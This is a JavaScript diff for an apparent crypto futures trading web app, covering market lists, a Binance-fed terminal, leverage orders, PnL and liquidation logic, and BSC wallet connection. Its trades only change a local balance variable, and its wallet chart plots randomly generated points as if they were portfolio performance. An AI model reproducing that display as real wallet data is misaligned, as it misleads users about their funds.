+    const listEl=document.getElementById('mktList');
+    if(!searchResults.length){
+        listEl.innerHTML='<div style="padding:40px;text-align:center;color:var(--t3);font-size:13px;">No results found</div>';
+        return;
+    }
+    let html='';
+    searchResults.forEach(p=>{
+        const md=marketData[p.id]||{price:p.price,chg:p.chg};
+        const isUp=(md.chg||0)>=0;
+        const knownPair=PAIR_MAP[p.id];
+        const imgSrc=knownPair?`https://s2.coinmarketcap.com/static/img/coins/64x64/${knownPair.img}.png`:LOGO;
+        html+=`
+        <div class="mkt-coin-row" onclick="openTerminal('${p.id}')">
+            <div class="mkt-coin-left">
+                <img class="mkt-coin-icon" src="${imgSrc}" onerror="this.src='${LOGO}'" loading="lazy">
+                <div class="mkt-coin-meta">
+                    <div class="mkt-coin-sym">${p.sym}<span style="font-size:10px;color:var(--t3);font-weight:500;margin-left:3px;">PERP</span></div>
+                    <div class="mkt-coin-sub">${formatVol(md.qvol||p.qvol||0)}</div>
+                </div>
+            </div>
+            <div class="mkt-coin-price" id="px_${p.id}">$${formatPrice(md.price||0)}</div>
+            <div class="mkt-coin-chg">
+                <span class="chg-pill ${isUp?'up':'dn'}" id="chg_${p.id}">${(isUp?'+':'')+(md.chg||0).toFixed(2)}%</span>
+            </div>
+        </div>`;
+    });
+    listEl.innerHTML=html;
+}
+
+// =============================================
+// MARKET LIST RENDER
+// =============================================
+function getFilteredPairs(){
+    let pairs=FUTURES_PAIRS.filter(p=>{
+        if(currentCat==='fav') return favs.has(p.id);
+        if(currentCat!=='all') return p.cat===currentCat;
+        return true;
+    });
+    if(currentSort==='chg'){
+        pairs.sort((a,b)=>(marketData[b.id]?.chg||0)-(marketData[a.id]?.chg||0));
+    } else if(currentSort==='vol'){
+        pairs.sort((a,b)=>(marketData[b.id]?.qvol||0)-(marketData[a.id]?.qvol||0));
+    } else {
+        pairs.sort((a,b)=>a.sym.localeCompare(b.sym));
+    }
+    return pairs;
+}
+
+function renderMarketList(){
+    if(searchMode) return;
+    const pairs=getFilteredPairs();
+    if(!pairs.length){
+        document.getElementById('mktList').innerHTML='<div style="padding:40px;text-align:center;color:var(--t3);font-size:13px;">No pairs found</div>';
+        return;
+    }
+    let html='';
+    pairs.forEach(p=>{
+        const md=marketData[p.id]||{};
+        const px=md.price||0;
+        const chg=md.chg||0;
+        const isUp=chg>=0;
+        const dispPx=px===0?'—':formatPrice(px);
+        html+=`
+        <div class="mkt-coin-row" id="row_${p.id}" onclick="openTerminal('${p.id}')">
+            <div class="mkt-coin-left">
+                <img class="mkt-coin-icon" src="https://s2.coinmarketcap.com/static/img/coins/64x64/${p.img}.png" onerror="this.src='${LOGO}'" loading="lazy">
+                <div class="mkt-coin-meta">
+                    <div class="mkt-coin-sym">${p.sym}<span style="font-size:10px;color:var(--t3);font-weight:500;margin-left:3px;">PERP</span></div>
+                    <div class="mkt-coin-sub">${formatVol(md.qvol||0)}</div>
+                </div>
+            </div>
+            <div class="mkt-coin-price" id="px_${p.id}">$${dispPx}</div>
+            <div class="mkt-coin-chg">
+                <span class="chg-pill ${isUp?'up':'dn'}" id="chg_${p.id}">${(isUp?'+':'')+chg.toFixed(2)}%</span>
+            </div>
+        </div>`;
+    });
+    document.getElementById('mktList').innerHTML=html;
+}
+
+function setMktCat(cat,el){
+    document.querySelectorAll('.mkt-cat').forEach(c=>c.classList.remove('active'));
+    el.classList.add('active');
+    currentCat=cat;
+    searchMode=false;
+    document.getElementById('mktSearchInput').value='';
+    renderMarketList();
+}
+
+function toggleSort(){
+    const sorts=['vol','chg','alpha'];
+    const labels={vol:'Vol ↓',chg:'Chg ↓',alpha:'A-Z'};
+    currentSort=sorts[(sorts.indexOf(currentSort)+1)%sorts.length];
+    document.getElementById('mktSortBtn').innerHTML=`<svg width="12" height="12" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24"><path stroke-linecap="round" d="M3 6h18M7 12h10M10 18h4"/></svg> ${labels[currentSort]}`;
+    renderMarketList();
+}
+
+// =============================================
+// HOME MARKET LIST
+// =============================================
+function renderHomeMarketList(){
+    const listEl=document.getElementById('homeMarketList');
+    if(!listEl) return;
+    const topPairs=FUTURES_PAIRS.slice(0,15);
+    let html='';
+    topPairs.forEach((p,i)=>{
+        const md=marketData[p.id]||{price:0,chg:0};
+        const isUp=md.chg>=0;
+        const dispPx=md.price===0?'—':formatPrice(md.price);
+        html+=`
+        <div class="home-mkt-row" onclick="openTerminal('${p.id}')">
+            <div class="home-rank">${i+1}</div>
+            <img class="home-mkt-ico" src="https://s2.coinmarketcap.com/static/img/coins/64x64/${p.img}.png" onerror="this.src='${LOGO}'" loading="lazy">
+            <div class="home-mkt-meta">
+                <div class="home-mkt-sym">${p.sym}/USDT</div>
+                <div class="home-mkt-sub">Futures · ${formatVol(md.qvol||0)}</div>
+            </div>
+            <div class="home-mkt-vals">
+                <div class="home-mkt-px" id="home_px_${p.id}">$${dispPx}</div>
+                <div class="chg-pill ${isUp?'up':'dn'}" style="font-size:10px;padding:3px 6px;margin-top:3px;" id="home_chg_${p.id}">${(isUp?'+':'')+md.chg.toFixed(2)}%</div>
+            </div>
+        </div>`;
+    });
+    listEl.innerHTML=html;
+}
+
+// =============================================
+// FORMAT HELPERS
+// =============================================
+function formatPrice(p){
+    if(!p||p===0) return '—';
+    if(p>=10000) return p.toLocaleString('en-US',{minimumFractionDigits:1,maximumFractionDigits:1});
+    if(p>=1000) return p.toLocaleString('en-US',{minimumFractionDigits:2,maximumFractionDigits:2});
+    if(p>=1) return p.toLocaleString('en-US',{minimumFractionDigits:2,maximumFractionDigits:4});
+    if(p>=0.01) return p.toFixed(5);
+    if(p>=0.0001) return p.toFixed(7);
+    return p.toFixed(10);
+}
+function formatVol(v){
+    if(!v||v===0) return 'Vol —';
+    if(v>=1e9) return 'Vol $'+(v/1e9).toFixed(2)+'B';
+    if(v>=1e6) return 'Vol $'+(v/1e6).toFixed(1)+'M';
+    if(v>=1e3) return 'Vol $'+(v/1e3).toFixed(1)+'K';
+    return 'Vol $'+v.toFixed(0);
+}
+
+// =============================================
+// TRADING TERMINAL
+// =============================================
+function openTerminal(pairId){
+    let pair=PAIR_MAP[pairId];
+    if(!pair){
+        const sym=pairId.replace('USDT','');
+        pair={id:pairId,sym:sym,name:sym,img:'1',cat:'other'};
+    }
+    currentPair=pair;
+    termPriceHistory=[];
+
+    document.getElementById('termIcon').src=`https://s2.coinmarketcap.com/static/img/coins/64x64/${pair.img}.png`;
+    document.getElementById('termIcon').onerror=function(){this.src=LOGO;};
+    document.getElementById('termSym').textContent=pair.sym+'/USDT';
+    document.getElementById('termFavBtn').textContent=favs.has(pair.id)?'★':'☆';
+
+    const md=marketData[pair.id]||{};
+    updateTerminalPriceDisplay(md.price||0,md.chg||0,md.high||0,md.low||0,md.qvol||0);
+    updateOrderSummary();
+
+    // FIX 2: Available balance = usdtBal minus locked margins
+    const lockedMargin=openPositions.filter(p=>p.status==='open').reduce((s,p)=>s+p.margin,0);
+    const availUsdt=Math.max(0,usdtBal-lockedMargin);
+    document.getElementById('termAvailBal').textContent=availUsdt.toFixed(2);
+    document.getElementById('markPriceLabel').textContent='$'+(md.price?formatPrice(md.price):'—');
+
+    renderPositions();
+    document.getElementById('terminalView').classList.add('show');
+    startTerminalStreams(pairId);
+    startPnlLoop();
+
+    setTimeout(()=>{ generateTerminalChart(); },100);
+}
+
+function closeTerminal(){
+    document.getElementById('terminalView').classList.remove('show');
+    if(terminalWs){ try{terminalWs.close();}catch(e){} terminalWs=null; }
+    if(orderbookWs){ try{orderbookWs.close();}catch(e){} orderbookWs=null; }
+}
+
+function toggleTermFav(){
+    if(!currentPair) return;
+    if(favs.has(currentPair.id)){
+        favs.delete(currentPair.id);
+        document.getElementById('termFavBtn').textContent='☆';
+        toast2('Removed from favorites','white');
+    } else {
+        favs.add(currentPair.id);
+        document.getElementById('termFavBtn').textContent='★';
+        toast2('Added to favorites ⭐','green');
+    }
+    localStorage.setItem('mkt_favs',JSON.stringify([...favs]));
+}
+
+// =============================================
+// TERMINAL PRICE DISPLAY
+// =============================================
+function updateTerminalPriceDisplay(px,chg,high,low,qvol){
+    const priceEl=document.getElementById('termPrice');
+    const prev=parseFloat(priceEl.dataset.lastPx||'0')||0;
+    if(px>prev) priceEl.style.color='var(--green)';
+    else if(px<prev&&prev>0) priceEl.style.color='var(--red)';
+    else priceEl.style.color='var(--t1)';
+    priceEl.dataset.lastPx=px;
+    priceEl.textContent='$'+formatPrice(px);
+    document.getElementById('termPriceSub').textContent='≈ $'+formatPrice(px);
+    const chgEl=document.getElementById('termChg');
+    chgEl.textContent=(chg>=0?'+':'')+chg.toFixed(2)+'%';
+    chgEl.style.color=chg>=0?'var(--green)':'var(--red)';
+    document.getElementById('termHigh').textContent='$'+formatPrice(high);
+    document.getElementById('termLow').textContent='$'+formatPrice(low);
+    const vStr=qvol>=1e9?(qvol/1e9).toFixed(2)+'B':(qvol/1e6).toFixed(1)+'M';
+    document.getElementById('termVol').textContent='$'+vStr;
+}
+
+// =============================================
+// TERMINAL WEBSOCKET STREAMS
+// =============================================
+function startTerminalStreams(pairId){
+    if(terminalWs){ try{terminalWs.close();}catch(e){} }
+    if(orderbookWs){ try{orderbookWs.close();}catch(e){} }
+
+    const sym=pairId.toLowerCase();
+
+    terminalWs=new WebSocket(`wss://fstream.binance.com/ws/${sym}@ticker`);
+    terminalWs.onmessage=e=>{
+        try{
+            const d=JSON.parse(e.data);
+            const px=parseFloat(d.c);
+            const chg=parseFloat(d.P);
+            const high=parseFloat(d.h);
+            const low=parseFloat(d.l);
+            const qvol=parseFloat(d.q);
+
+            if(marketData[pairId]){
+                marketData[pairId].prevPrice=marketData[pairId].price;
+                marketData[pairId].price=px;
+                marketData[pairId].chg=chg;
+                marketData[pairId].high=high;
+                marketData[pairId].low=low;
+                marketData[pairId].qvol=qvol;
+            }
+
+            termPriceHistory.push(px);
+            if(termPriceHistory.length>250) termPriceHistory.shift();
+
+            updateTerminalPriceDisplay(px,chg,high,low,qvol);
+            updateTerminalChart();
+            document.getElementById('markPriceLabel').textContent='$'+formatPrice(px);
+            updateOrderSummary();
+        }catch(e){}
+    };
+    terminalWs.onerror=()=>{};
+    terminalWs.onclose=()=>{};
+
+    orderbookWs=new WebSocket(`wss://fstream.binance.com/ws/${sym}@depth5@250ms`);
+    orderbookWs.onmessage=e=>{
+        try{
+            const d=JSON.parse(e.data);
+            const asks=d.a||d.asks||[];
+            const bids=d.b||d.bids||[];
+            if(asks.length>0||bids.length>0){ renderOrderBook(asks,bids); }
+        }catch(e){}
+    };
+    orderbookWs.onerror=()=>{};
+    orderbookWs.onclose=()=>{};
+}
+
+// =============================================
+// LIVE ORDER BOOK
+// =============================================
+function renderOrderBook(asks,bids){
+    const asksEl=document.getElementById('obAsks');
+    const bidsEl=document.getElementById('obBids');
+    if(!asksEl||!bidsEl) return;
+
+    const topAsks=asks.slice(0,4);
+    const topBids=bids.slice(0,4);
+    const maxAsk=topAsks.length?Math.max(...topAsks.map(a=>parseFloat(a[1]))):1;
+    const maxBid=topBids.length?Math.max(...topBids.map(b=>parseFloat(b[1]))):1;
+
+    const askHtml=topAsks.map(([price,qty])=>{
+        const pct=Math.min(100,(parseFloat(qty)/maxAsk)*100);
+        return `<div class="ob-row"><div class="ob-row-bg" style="width:${pct.toFixed(1)}%"></div><span class="ob-price">${formatPrice(parseFloat(price))}</span><span class="ob-size">${parseFloat(qty).toFixed(2)}</span></div>`;
+    }).join('');
+    const bidHtml=topBids.map(([price,qty])=>{
+        const pct=Math.min(100,(parseFloat(qty)/maxBid)*100);
+        return `<div class="ob-row"><div class="ob-row-bg" style="width:${pct.toFixed(1)}%"></div><span class="ob-price">${formatPrice(parseFloat(price))}</span><span class="ob-size">${parseFloat(qty).toFixed(2)}</span></div>`;
+    }).join('');
+
+    asksEl.innerHTML=`<div class="ob-header"><span>ASKS</span><span>SIZE</span></div>${askHtml}`;
+    bidsEl.innerHTML=`<div class="ob-header"><span>BIDS</span><span>SIZE</span></div>${bidHtml}`;
+}
+
+// =============================================
+// TERMINAL CHART
+// =============================================
+async function generateTerminalChart(){
+    const canvas=document.getElementById('termCanvas');
+    const ctx=canvas?.getContext('2d');
+    if(ctx){ ctx.clearRect(0,0,canvas.width,canvas.height); }
+    if(!currentPair) return;
+    const sym=currentPair.id;
+    let tf=(currentTermTF||'1m').toLowerCase();
+    try{
+        const res=await fetch(`https://fapi.binance.com/fapi/v1/klines?symbol=${sym}&interval=${tf}&limit=100`);
+        const data=await res.json();
+        termPriceHistory=data.map(candle=>parseFloat(candle[4]));
+        updateTerminalChart();
+    }catch(e){
+        const md=marketData[sym]||{};
+        termPriceHistory=[md.price||0];
+        updateTerminalChart();
+    }
+}
+
+function updateTerminalChart(){
+    const canvas=document.getElementById('termCanvas');
+    const area=document.getElementById('termChartArea');
+    if(!canvas||!area||termPriceHistory.length<2) return;
+
+    const dpr=window.devicePixelRatio||1;
+    const W=area.clientWidth,H=area.clientHeight;
+    if(!W||!H) return;
+    canvas.width=W*dpr; canvas.height=H*dpr;
+    const ctx=canvas.getContext('2d');
+    ctx.scale(dpr,dpr);
+
+    const pts=termPriceHistory;
+    const mn=Math.min(...pts),mx=Math.max(...pts);
+    const rng=mx-mn||mn*0.01||1;
+    const padX=8,padY=12;
+
+    const toX=i=>padX+(i/(pts.length-1))*(W-padX*2);
+    const toY=v=>H-padY-((v-mn)/rng)*(H-padY*2);
+    const coords=pts.map((p,i)=>({x:toX(i),y:toY(p)}));
+
+    const isPositive=pts[pts.length-1]>=pts[0];
+    const lineColor=isPositive?'#30D158':'#FF453A';
+    const fillColorA=isPositive?'rgba(48,209,88,0.18)':'rgba(255,69,58,0.18)';
+    const fillColorB=isPositive?'rgba(48,209,88,0.01)':'rgba(255,69,58,0.01)';
+
+    const grad=ctx.createLinearGradient(0,0,0,H);
+    grad.addColorStop(0,fillColorA);
+    grad.addColorStop(1,fillColorB);
+
+    ctx.beginPath();
+    ctx.moveTo(coords[0].x,H);
+    ctx.lineTo(coords[0].x,coords[0].y);
+    coords.forEach(c=>ctx.lineTo(c.x,c.y));
+    ctx.lineTo(coords[coords.length-1].x,H);
+    ctx.fillStyle=grad;
+    ctx.fill();
+
+    ctx.beginPath();
+    ctx.moveTo(coords[0].x,coords[0].y);
+    coords.forEach(c=>ctx.lineTo(c.x,c.y));
+    ctx.strokeStyle=lineColor;
+    ctx.lineWidth=1.5;
+    ctx.lineJoin='round';
+    ctx.lineCap='round';
+    ctx.stroke();
+
+    const last=coords[coords.length-1];
+    ctx.beginPath();
+    ctx.arc(last.x,last.y,4,0,Math.PI*2);
+    ctx.fillStyle=lineColor;
+    ctx.shadowBlur=10;
+    ctx.shadowColor=lineColor;
+    ctx.fill();
+    ctx.shadowBlur=0;
+
+    const currentPx=pts[pts.length-1];
+    const labelText='$'+formatPrice(currentPx);
+    const labelW=ctx.measureText(labelText).width+10;
+    const labelX=Math.min(last.x+6,W-labelW-4);
+    const labelY=Math.max(last.y-8,12);
+    ctx.fillStyle='rgba(0,0,0,0.75)';
+    ctx.beginPath();
+    ctx.roundRect(labelX,labelY-10,labelW,18,4);
+    ctx.fill();
+    ctx.fillStyle=lineColor;
+    ctx.font='bold 10px '+getComputedStyle(document.body).fontFamily;
+    ctx.fillText(labelText,labelX+5,labelY+2);
+}
+
+function setTermTF(tf,el){
+    document.querySelectorAll('.chart-tf-pill').forEach(p=>p.classList.remove('active'));
+    el.classList.add('active');
+    currentTermTF=tf;
+    generateTerminalChart();
+}
+
+// =============================================
+// TRADE CONTROLS
+// =============================================
+function setOrderType(type,el){
+    document.querySelectorAll('.ot-tab').forEach(t=>t.classList.remove('active'));
+    el.classList.add('active');
+    orderType=type;
+    document.getElementById('limitPriceField').style.display=(type!=='market'?'block':'none');
+    updateOrderSummary();
+}
+function onLevChange(v){
+    currentLev=parseInt(v);
+    document.getElementById('levBadge').textContent=v+'×';
+    document.querySelectorAll('.lev-preset').forEach(p=>p.classList.remove('active'));
+    updateOrderSummary();
+}
+function setLev(v){
+    currentLev=v;
+    document.getElementById('levSlider').value=v;
+    document.getElementById('levBadge').textContent=v+'×';
+    document.querySelectorAll('.lev-preset').forEach(p=>{
+        p.classList.toggle('active',parseInt(p.textContent)===v);
+    });
+    updateOrderSummary();
+}
+function setTradeMax(){
+    const lockedMargin=openPositions.filter(p=>p.status==='open').reduce((s,p)=>s+p.margin,0);
+    const avail=Math.max(0,usdtBal-lockedMargin);
+    document.getElementById('tradeMargin').value=avail.toFixed(2);
+    updateOrderSummary();
+}
+function setPct(pct){
+    const lockedMargin=openPositions.filter(p=>p.status==='open').reduce((s,p)=>s+p.margin,0);
+    const avail=Math.max(0,usdtBal-lockedMargin);
+    document.getElementById('tradeMargin').value=(avail*pct).toFixed(2);
+    updateOrderSummary();
+}
+
+function updateOrderSummary(){
+    const margin=parseFloat(document.getElementById('tradeMargin')?.value)||0;
+    const lev=currentLev;
+    let px=currentPair?marketData[currentPair.id]?.price||0:0;
+    if(orderType!=='market'){
+        const limitPx=parseFloat(document.getElementById('limitPriceInput').value);
+        if(limitPx>0) px=limitPx;
+    }
+    const posSize=margin*lev;
+    const fee=posSize*0.0002;
+    const total=margin+fee;
+    let liqPx='—';
+    if(px>0&&margin>0){
+        const liqPct=1/lev*0.85;
+        liqPx='$'+formatPrice(px*(1-liqPct));
+    }
+    document.getElementById('osSizeVal').textContent=posSize>0?posSize.toFixed(2)+' USDT':'— USDT';
+    document.getElementById('osLiqVal').textContent=liqPx;
+    document.getElementById('osFeeVal').textContent=fee>0?fee.toFixed(4)+' USDT':'— USDT';
+    document.getElementById('osTotalVal').textContent=total>0?total.toFixed(2)+' USDT':'— USDT';
+}
+
+// =============================================
+// FIX 2: EXECUTE TRADE — REAL BALANCE DEDUCTION
+// =============================================
+function executeTrade(side){
+    if(!account) return toast2('Connect wallet first','red');
+    if(!currentPair) return;
+
+    const md=marketData[currentPair.id];
+    if(!md||!md.price) return toast2('Waiting for price feed...','white');
+
+    const margin=parseFloat(document.getElementById('tradeMargin').value)||0;
+    if(margin<=0) return toast2('Enter margin amount','red');
+    if(margin<1) return toast2('Minimum 1 USDT margin','red');
+
+    // Calculate locked margin from existing open positions
+    const lockedMargin=openPositions.filter(p=>p.status==='open').reduce((s,p)=>s+p.margin,0);
+    const availUsdt=Math.max(0,usdtBal-lockedMargin);
+    if(margin>availUsdt) return toast2('Insufficient USDT balance','red');
+
+    let entryPrice=md.price;
+    let posStatus='open';
+
+    if(orderType!=='market'){
+        const limitPx=parseFloat(document.getElementById('limitPriceInput').value);
+        if(!limitPx||limitPx<=0) return toast2('Enter valid Limit Price','red');
+        entryPrice=limitPx;
+        posStatus='pending';
+        toast2(`${orderType.toUpperCase()} ${side} Placed at $${formatPrice(entryPrice)}`,'green');
+    } else {
+        // FIX: Actually deduct from usdtBal for market orders immediately
+        const fee=margin*currentLev*0.0002;
+        usdtBal=Math.max(0,usdtBal-margin-fee);
+        toast2(`${side} ${currentPair.sym} opened @ $${formatPrice(entryPrice)}`,'green');
+    }
+
+    const pos={
+        id:Date.now(),
+        pairId:currentPair.id,
+        sym:currentPair.sym,
+        img:currentPair.img,
+        side:side,
+        entry:entryPrice,
+        margin:margin,
+        lev:currentLev,
+        status:posStatus,
+        currentPnl:0,
+        roe:0,
+        time:new Date().toLocaleTimeString('en-US',{hour:'2-digit',minute:'2-digit'})
+    };
+
+    openPositions.push(pos);
+    renderPositions();
+    updateTerminalBalances();
+    updateOrderSummary();
+    updateDOMBalancesLocally();
+    saveTx((orderType==='market'?'OPEN_':'LIMIT_')+side,margin.toFixed(2),'USDT');
+
+    // Clear margin input after trade
+    document.getElementById('tradeMargin').value='';
+    if(orderType!=='market') document.getElementById('limitPriceInput').value='';
+}
+
+function closePosition(posId){
+    const pos=openPositions.find(p=>p.id===posId);
+    if(!pos) return;
+
+    if(pos.status==='open'){
+        const pnl=pos.currentPnl||0;
+        // Return margin + PNL back to wallet
+        usdtBal+=pos.margin+Math.max(-pos.margin, pnl);
+        toast2(`Closed: ${pnl>=0?'+':''}$${Math.abs(pnl).toFixed(2)} PNL`,pnl>=0?'green':'red');
+        saveTx('CLOSE_'+pos.side,pnl.toFixed(2),'USDT');
+    } else {
+        // Pending order — refund margin (was not deducted for limit)
+        toast2(`Canceled Pending ${pos.side} Order`,'white');
+        saveTx('CANCEL_'+pos.side,pos.margin.toFixed(2),'USDT');
+    }
+
+    openPositions=openPositions.filter(p=>p.id!==posId);
+    renderPositions();
+    updateTerminalBalances();
+    updateDOMBalancesLocally();
+}
+
+function updateTerminalBalances(){
+    const lockedMargin=openPositions.filter(p=>p.status==='open').reduce((s,p)=>s+p.margin,0);
+    const avail=Math.max(0,usdtBal-lockedMargin);
+    document.getElementById('termAvailBal').textContent=avail.toFixed(2);
+}
+
+// =============================================
+// FIX 3: LIVE PNL — Updates every 500ms via interval, no more stale display
+// =============================================
+function updateLivePNL(){
+    openPositions.forEach(p=>{
+        if(p.status!=='open') return;
+        const px=marketData[p.pairId]?.price||p.entry;
+        if(!px) return;
+        const priceDiff=p.side==='LONG'?(px-p.entry)/p.entry:(p.entry-px)/p.entry;
+        p.currentPnl=p.margin*priceDiff*p.lev;
+        p.roe=priceDiff*p.lev*100;
+
+        // Update PNL display in card
+        const card=document.getElementById('posCard_'+p.id);
+        if(card){
+            const pnlEl=card.querySelector('.pos-pnl-main');
+            const roeEl=card.querySelector('[data-roe]');
+            if(pnlEl){
+                pnlEl.textContent=(p.currentPnl>=0?'+$':'-$')+Math.abs(p.currentPnl).toFixed(2);
+                pnlEl.style.color=p.currentPnl>=0?'var(--green)':'var(--red)';
+            }
+            if(roeEl){
+                roeEl.textContent=(p.roe>=0?'+':'')+p.roe.toFixed(2)+'%';
+                roeEl.style.color=p.currentPnl>=0?'var(--green)':'var(--red)';
+            }
+            // Update mark price in card
+            const mpEl=card.querySelector('[data-markpx]');
+            if(mpEl) mpEl.textContent='$'+formatPrice(px);
+        }
+
+        // Liquidation check
+        const priceMoved=Math.abs(priceDiff);
+        if(priceMoved>=1/p.lev*0.85){
+            toast2(`${p.sym} ${p.side} LIQUIDATED!`,'red');
+            saveTx('LIQUIDATED',(-p.margin).toFixed(2),'USDT');
+            openPositions=openPositions.filter(op=>op.id!==p.id);
+            renderPositions();
+            updateTerminalBalances();
+            updateDOMBalancesLocally();
+        }
+    });
+}
+
+function renderPositions(){
+    document.getElementById('posCountBadge').textContent=openPositions.length;
+    if(!openPositions.length){
+        document.getElementById('positionsList').innerHTML='<div class="no-pos">No open positions</div>';
+        return;
+    }
+    let html='';
+    openPositions.forEach(p=>{
+        const pnl=p.currentPnl||0;
+        const roe=p.roe||0;
+        const px=marketData[p.pairId]?.price||p.entry;
+        const isLong=p.side==='LONG';
+        const img=p.img?`https://s2.coinmarketcap.com/static/img/coins/64x64/${p.img}.png`:LOGO;
+        const isOpen=p.status==='open';
+
+        let pnlDisplay=isOpen
+            ?`<div class="pos-pnl-main" style="color:${pnl>=0?'var(--green)':'var(--red)'};">${pnl>=0?'+$':'-$'}${Math.abs(pnl).toFixed(2)}</div>`
+            :`<div class="pos-pnl-main" style="color:var(--t2);font-size:14px;">PENDING</div>`;
+
+        html+=`
+        <div class="pos-card ${isLong?'long':'short'}" id="posCard_${p.id}">
+            <div class="pos-card-header">
+                <div class="pos-card-title">
+                    <img src="${img}" onerror="this.src='${LOGO}'" style="width:22px;height:22px;border-radius:50%;object-fit:cover;background:transparent;">
+                    <span class="pos-card-sym">${p.sym}/USDT</span>
+                    <span class="pos-side-badge ${isLong?'long':'short'}">${p.side}</span>
+                    <span class="pos-lev-badge">${p.lev}×</span>
+                </div>
+                ${pnlDisplay}
+            </div>
+            <div class="pos-grid">
+                <div>
+                    <div class="pos-grid-lbl">Entry</div>
+                    <div class="pos-grid-val">$${formatPrice(p.entry)}</div>
+                </div>
+                <div>
+                    <div class="pos-grid-lbl">Margin</div>
+                    <div class="pos-grid-val">${p.margin.toFixed(2)} USDT</div>
+                </div>
+                <div>
+                    <div class="pos-grid-lbl">ROE %</div>
+                    <div class="pos-grid-val" data-roe style="color:${pnl>=0?'var(--green)':'var(--red)'};">${isOpen?(roe>=0?'+':'')+roe.toFixed(2)+'%':'—'}</div>
+                </div>
+                <div>
+                    <div class="pos-grid-lbl">Size</div>
+                    <div class="pos-grid-val">${(p.margin*p.lev).toFixed(0)} USDT</div>
+                </div>
+                <div>
+                    <div class="pos-grid-lbl">Mark Px</div>
+                    <div class="pos-grid-val" data-markpx>$${formatPrice(px)}</div>
+                </div>
+                <div>
+                    <div class="pos-grid-lbl">Liq. Est.</div>
+                    <div class="pos-grid-val" style="color:var(--red);font-size:11px;">$${isOpen?formatPrice(isLong?p.entry*(1-1/p.lev*0.85):p.entry*(1+1/p.lev*0.85)):'—'}</div>
+                </div>
+            </div>
+            <button class="btn-close-pos" onclick="closePosition(${p.id})">${isOpen?'Close Position':'Cancel Order'}</button>
+        </div>`;
+    });
+    document.getElementById('positionsList').innerHTML=html;
+}
+
+// =============================================
+// WALLET CHART
+// =============================================
+let mainChartPts=[];
+let walletChartAnim=null;
+
+function drawChart(cid,wid,pipId,tokenSym){
+    const canvas=document.getElementById(cid),wrap=document.getElementById(wid),pip=document.getElementById(pipId);
+    if(!canvas||!wrap) return;
+    const ctx=canvas.getContext('2d'),dpr=window.devicePixelRatio||1;
+    const W=wrap.clientWidth,H=wrap.clientHeight;
+    if(!W||!H) return;
+    canvas.width=W*dpr;canvas.height=H*dpr;ctx.scale(dpr,dpr);
+
+    let seed=Date.now();
+    function prng(){let x=Math.sin(seed++)*10000;return x-Math.floor(x);}
+    if(!mainChartPts.length){
+        let v=100;
+        for(let i=0;i<80;i++){v+=(prng()-0.47)*12;v=Math.max(20,Math.min(180,v));mainChartPts.push(v);}
+    }
+
+    let mouseX=-1;
+    const onMove=x=>{mouseX=x;redraw();};
+    wrap.onmousemove=e=>onMove(e.offsetX);
+    wrap.ontouchmove=e=>{e.preventDefault();onMove(e.touches[0].clientX-wrap.getBoundingClientRect().left);};
+    wrap.onmouseleave=wrap.ontouchend=()=>{mouseX=-1;pip.classList.remove('show');redraw();};
+
+    function redraw(){
+        ctx.clearRect(0,0,W,H);
+        const pts=mainChartPts;
+        const mn=Math.min(...pts),mx=Math.max(...pts),rng=mx-mn||1;
+        const coords=pts.map((p,i)=>({x:i*(W/(pts.length-1)),y:H-((p-mn)/rng)*(H*0.7)-H*0.12}));
+
+        const grad=ctx.createLinearGradient(0,0,0,H);
+        grad.addColorStop(0,'rgba(38,161,123,0.25)');
+        grad.addColorStop(1,'rgba(38,161,123,0)');
+        ctx.beginPath();ctx.moveTo(coords[0].x,H);ctx.lineTo(coords[0].x,coords[0].y);
+        coords.forEach(c=>ctx.lineTo(c.x,c.y));ctx.lineTo(coords[coords.length-1].x,H);
+        ctx.fillStyle=grad;ctx.fill();
+
+        ctx.beginPath();ctx.moveTo(coords[0].x,coords[0].y);coords.forEach(c=>ctx.lineTo(c.x,c.y));
+        ctx.strokeStyle='#26A17B';ctx.lineWidth=2;ctx.lineJoin='round';ctx.lineCap='round';ctx.stroke();
+
+        if(mouseX>=0&&mouseX<=W){
+            const idx=Math.min(Math.round(mouseX/W*(pts.length-1)),pts.length-1);
+            const c=coords[idx];
+            ctx.beginPath();ctx.setLineDash([4,4]);ctx.strokeStyle='rgba(255,255,255,0.2)';ctx.lineWidth=1;ctx.moveTo(c.x,0);ctx.lineTo(c.x,H);ctx.stroke();ctx.setLineDash([]);
+            ctx.beginPath();ctx.arc(c.x,c.y,5,0,Math.PI*2);ctx.fillStyle='#fff';ctx.shadowBlur=10;ctx.shadowColor='#26A17B';ctx.fill();ctx.shadowBlur=0;
+            const pct=(((pts[idx]-pts[0])/pts[0])*100).toFixed(2);
+            pip.textContent=(pct>=0?'+':'')+pct+'%';pip.classList.add('show');
+        }
+    }
+    redraw();
+
+    if(walletChartAnim) cancelAnimationFrame(walletChartAnim);
+    let lastUpdate=0;
+    function animateWallet(ts){
+        if(!account){walletChartAnim=requestAnimationFrame(animateWallet);return;}
+        if(ts-lastUpdate>2500){
+            lastUpdate=ts;
+            const last=mainChartPts[mainChartPts.length-1];
+            const newV=last+(Math.random()-0.48)*4;
+            mainChartPts.push(Math.max(20,Math.min(180,newV)));
+            if(mainChartPts.length>120) mainChartPts.shift();
+            if(mouseX<0) redraw();
+        }
+        walletChartAnim=requestAnimationFrame(animateWallet);
+    }
+    walletChartAnim=requestAnimationFrame(animateWallet);
+}
+
+function animateValue(start,end,duration){
+    let startTimestamp=null;
+    const step=(timestamp)=>{
+        if(!startTimestamp) startTimestamp=timestamp;
+        const progress=Math.min((timestamp-startTimestamp)/duration,1);
+        const currentVal=(progress*(end-start)+start);
+        const formatted=currentVal.toLocaleString('en-US',{minimumFractionDigits:2,maximumFractionDigits:2});
+        const parts=formatted.split('.');
+        document.getElementById('mainValInt').innerText=parts[0];
+        document.getElementById('mainValDec').innerText='.'+(parts[1]||'00');
+        if(progress<1) window.requestAnimationFrame(step);
+    };
+    window.requestAnimationFrame(step);
+}
+
+// =============================================
+// WEB3 CONNECTION
+// =============================================
+function getWP(){return window.ethereum||window.BinanceChain||window.trustwallet;}
+
+async function enforceBSC(wp){
+    const cid=await wp.request({method:'eth_chainId'});
+    if(cid==='0x38'||cid===56||cid==='56') return;
+    toast2('Switching to BSC...','blue');
+    try{await wp.request({method:'wallet_switchEthereumChain',params:[{chainId:'0x38'}]});}
